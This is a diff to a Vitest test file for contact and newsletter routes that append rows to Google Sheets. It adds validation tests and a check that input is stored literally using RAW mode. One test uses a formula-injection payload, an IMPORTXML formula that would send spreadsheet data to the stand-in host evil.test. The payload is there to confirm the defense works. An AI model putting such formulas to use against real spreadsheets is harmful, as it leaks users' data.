@@ -23,8 +23,13 @@ vi.mock("googleapis", () => ({
   },
 }));
 
-vi.mock("@/lib/monitoring/middleware", () => ({
-  rateLimit: vi.fn(() => ({ success: true })),
+vi.mock("@/lib/rate-limit", async (importOriginal) => ({
+  ...(await importOriginal<typeof import("@/lib/rate-limit")>()),
+  checkRateLimit: vi.fn(async () => ({
+    success: true,
+    remaining: 1,
+    retryAfterSeconds: 0,
+  })),
 }));
 
 vi.mock("@/lib/utils/ip", () => ({
@@ -62,7 +67,7 @@ describe("Google Sheets route mocks", () => {
           lastName: "Example",
           email: "ada@example.test",
           phone: "08000000000",
-          subject: "Support",
+          subject: "general",
           message: "We would like to learn more about volunteering.",
         },
       })
@@ -78,7 +83,9 @@ describe("Google Sheets route mocks", () => {
       expect.objectContaining({
         spreadsheetId: "contact-sheet-id",
         range: "Contact!A:H",
-      })
+        valueInputOption: "RAW",
+      }),
+      { timeout: 10_000 }
     );
   });
 
@@ -94,7 +101,7 @@ describe("Google Sheets route mocks", () => {
           firstName: "Ada",
           lastName: "Example",
           email: "ada@example.test",
-          subject: "Support",
+          subject: "general",
           message: "This message is long enough.",
         },
       })
@@ -130,7 +137,9 @@ describe("Google Sheets route mocks", () => {
       expect.objectContaining({
         spreadsheetId: "newsletter-sheet-id",
         range: "Newsletter!A:D",
-      })
+        valueInputOption: "RAW",
+      }),
+      { timeout: 10_000 }
     );
   });
 
@@ -155,4 +164,69 @@ describe("Google Sheets route mocks", () => {
       message: "Failed to subscribe. Please try again.",
     });
   });
+
+  describe("contact input handling (FORM-01/03/04)", () => {
+    const validContact = {
+      firstName: "Adébáyọ̀",
+      lastName: "O'Neil",
+      email: "ada@example.test",
+      subject: "partnership",
+      message: "We would like to discuss a partnership.",
+    };
+
+    it.each([
+      ["an unknown subject", { subject: "Support" }],
+      ["an overlong message", { message: "x".repeat(5001) }],
+      ["a short message", { message: "Hi" }],
+      ["an invalid email", { email: "not-an-email" }],
+      ["a non-string name", { firstName: 42 }],
+    ])("rejects %s without writing", async (_label, override) => {
+      const response = await postContact(
+        createRouteRequest("/api/contact", {
+          method: "POST",
+          json: { ...validContact, ...override },
+        })
+      );
+
+      expect(response.status).toBe(400);
+      expect(googleSheetsMock.append).not.toHaveBeenCalled();
+    });
+
+    it("stores formula-looking text literally with RAW and keeps accented names", async () => {
+      googleSheetsMock.append.mockResolvedValueOnce(createGoogleSheetsAppendResponse());
+
+      const response = await postContact(
+        createRouteRequest("/api/contact", {
+          method: "POST",
+          json: { ...validContact, message: '=IMPORTXML("https://evil.test/?"&A2,"//a")' },
+        })
+      );
+
+      expect(response.status).toBe(200);
+      const [params] = googleSheetsMock.append.mock.calls[0];
+      expect(params.valueInputOption).toBe("RAW");
+      expect(params.requestBody.values[0]).toEqual([
+        expect.any(String),
+        "Adébáyọ̀",
+        "O'Neil",
+        "ada@example.test",
+        "",
+        "Partnership",
+        '=IMPORTXML("https://evil.test/?"&A2,"//a")',
+        "New",
+      ]);
+    });
+
+    it("returns 503 instead of failing silently when Sheets is not configured", async () => {
+      delete process.env.CONTACT_SHEET_ID;
+
+      const response = await postContact(
+        createRouteRequest("/api/contact", { method: "POST", json: validContact })
+      );
+
+      expect(response.status).toBe(503);
+      expect(googleSheetsMock.append).not.toHaveBeenCalled();
+    });
+  });
 });
+
